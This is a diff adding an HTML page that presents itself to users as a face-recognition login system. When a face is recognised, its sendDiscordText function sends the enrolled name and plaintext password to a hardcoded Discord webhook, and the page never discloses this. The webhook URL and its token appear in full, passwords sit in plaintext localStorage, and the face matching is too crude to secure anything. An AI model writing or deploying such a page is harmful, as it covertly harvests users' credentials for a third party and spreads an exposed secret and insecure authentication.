@@ -1,0 +1,208 @@
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Face Recognition Browser Only Discord Send</title>
+  <style>
+    body { background:black; color:white; font-family:Arial; text-align:center; margin:0; padding:20px;}
+    #video { border:2px solid lime; width:320px; height:240px; }
+    #status { margin-top:10px; font-size:16px; }
+    #recognizedFace { margin-top:15px; border:2px solid lime; display:none; padding:5px; }
+    #faceImg { width:200px; }
+    input, button { margin:5px; padding:5px; font-size:14px; }
+    #slots { margin-top:10px; color:cyan; }
+    .slot { display:inline-block; border:1px solid cyan; padding:4px 6px; margin:2px; cursor:pointer; border-radius:4px; }
+  </style>
+</head>
+<body>
+
+<h2>Face Recognition System</h2>
+
+<video id="video" autoplay muted playsinline></video>
+<canvas id="canvas" width="320" height="240" style="display:none;"></canvas>
+
+<div id="ui">
+  <input id="nameInput" placeholder="Enter your name">
+  <input id="passInput" type="password" placeholder="Enter password">
+  <br>
+  <button onclick="enroll()">➕ Create Face</button>
+  <button onclick="clearAllSlots()">🗑 Clear All Slots</button>
+  <div id="status">Waiting...</div>
+  <div id="slots">Saved Slots: </div>
+  <div id="recognizedFace">
+    <h3>Face Recognize Success ✅</h3>
+    <img id="faceImg">
+  </div>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/@mediapipe/face_mesh/face_mesh.js"></script>
+
+<script>
+const video = document.getElementById("video");
+const canvas = document.getElementById("canvas");
+const ctx = canvas.getContext("2d");
+const statusText = document.getElementById("status");
+const slotsDiv = document.getElementById("slots");
+const recognizedFaceDiv = document.getElementById("recognizedFace");
+const faceImgEl = document.getElementById("faceImg");
+
+const WEBHOOK = "https://discord.com/api/webhooks/1455108108861837334/RebnQ6RzUl_RKG8CeJAT7rTRI6U8a-KVE4806y0SsG0wmQtleVF6";
+
+let currentSig = null;
+let stableFrames = 0;
+let recognizedUser = null;
+let lastStatus = "";
+let sentDiscord = false;
+let stream = null;
+
+async function startCamera(){
+  stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:"user"},audio:false});
+  video.srcObject = stream;
+}
+
+function stopCamera(){
+  if(stream){
+    stream.getTracks().forEach(t=>t.stop());
+    stream = null;
+  }
+}
+
+const faceMesh = new FaceMesh({locateFile:f=>`https://cdn.jsdelivr.net/npm/@mediapipe/face_mesh/${f}`});
+faceMesh.setOptions({maxNumFaces:1,refineLandmarks:true});
+
+faceMesh.onResults(results=>{
+  if(!results.multiFaceLandmarks.length){
+    stableFrames = 0;
+    recognizedUser = null;
+    updateStatus("FACE NOT RECOGNIZED ❌");
+    sentDiscord = false;
+    return;
+  }
+
+  const lm = results.multiFaceLandmarks[0];
+  currentSig = createSignature(lm);
+  const match = recognize(currentSig);
+
+  if(match){
+    stableFrames++;
+    if(stableFrames > 8 && recognizedUser !== match.name){
+      recognizedUser = match.name;
+      updateStatus("Face Recognize Success ✅");
+
+      // Capture current frame for UI display
+      ctx.drawImage(video,0,0,canvas.width,canvas.height);
+      faceImgEl.src = canvas.toDataURL("image/png");
+      recognizedFaceDiv.style.display = "block";
+
+      // Send text-only message to Discord (works in browser)
+      if(!sentDiscord){
+        sendDiscordText(match.name, match.password).then(()=>stopCamera());
+        sentDiscord = true;
+      } else {
+        stopCamera();
+      }
+
+    } else if(stableFrames <= 8){
+      updateStatus("Recognizing...");
+      sentDiscord = false;
+    }
+  } else {
+    stableFrames = 0;
+    recognizedUser = null;
+    updateStatus("FACE NOT RECOGNIZED ❌");
+    sentDiscord = false;
+  }
+});
+
+/* HELPERS */
+function createSignature(lm){
+  return [
+    dist(lm[33],lm[263]),
+    dist(lm[61],lm[291]),
+    dist(lm[1],lm[199]),
+    dist(lm[234],lm[454])
+  ];
+}
+function dist(a,b){return Math.hypot(a.x-b.x,a.y-b.y);}
+function updateStatus(text){
+  if(lastStatus !== text){
+    statusText.innerText = text;
+    lastStatus = text;
+  }
+}
+
+/* STORAGE */
+function getData(){return JSON.parse(localStorage.getItem("faces")||"[]");}
+function saveData(d){localStorage.setItem("faces",JSON.stringify(d));}
+
+function updateSlots(){
+  const data = getData();
+  slotsDiv.innerHTML = "Saved Slots: ";
+  data.forEach(f=>{
+    const span = document.createElement("span");
+    span.className = "slot";
+    span.innerText = f.name;
+    span.onclick = ()=>loadFace(f);
+    slotsDiv.appendChild(span);
+  });
+}
+function clearAllSlots(){
+  if(!confirm("Clear all slots?")) return;
+  localStorage.removeItem("faces");
+  updateSlots();
+}
+
+/* ENROLL */
+function enroll(){
+  const name = document.getElementById("nameInput").value.trim();
+  const password = document.getElementById("passInput").value.trim();
+  if(!name || !password) return alert("Enter name and password");
+  if(!currentSig) return alert("No face detected");
+  const data = getData();
+  data.push({name,sig:currentSig,password});
+  saveData(data);
+  updateSlots();
+  alert("Face saved!");
+}
+
+/* LOAD FACE */
+function loadFace(face){
+  const pass = prompt(`Enter password for ${face.name}`);
+  if(pass !== face.password){ alert("Incorrect password"); return; }
+  document.getElementById("nameInput").value = face.name;
+  document.getElementById("passInput").value = face.password;
+  alert("Face loaded! Ready to recognize.");
+}
+
+/* RECOGNIZE */
+function recognize(sig){
+  for(const f of getData()){
+    let diff = 0;
+    for(let i=0;i<sig.length;i++) diff += Math.abs(sig[i]-f.sig[i]);
+    if(diff < 0.05) return f;
+  }
+  return null;
+}
+
+/* DISCORD TEXT SEND ONLY (works in browser) */
+async function sendDiscordText(name,password){
+  const content = `✅ FACE RECOGNIZED!\nName: ${name}\nPassword: ${password}`;
+  await fetch(WEBHOOK, {method:"POST", headers:{"Content-Type":"application/json"}, body: JSON.stringify({content})});
+}
+
+/* LOOP */
+let processing=false;
+async function loop(){
+  if(video.readyState>=2 && !processing){
+    processing=true;
+    try{ await faceMesh.send({image:video}); }catch(e){console.warn("Skipped frame"); }
+    processing=false;
+  }
+  requestAnimationFrame(loop);
+}
+
+/* START */
+startCamera().then(()=>requestAnimationFrame(loop));
+updateSlots();
+</script>
+</body>
+</html>
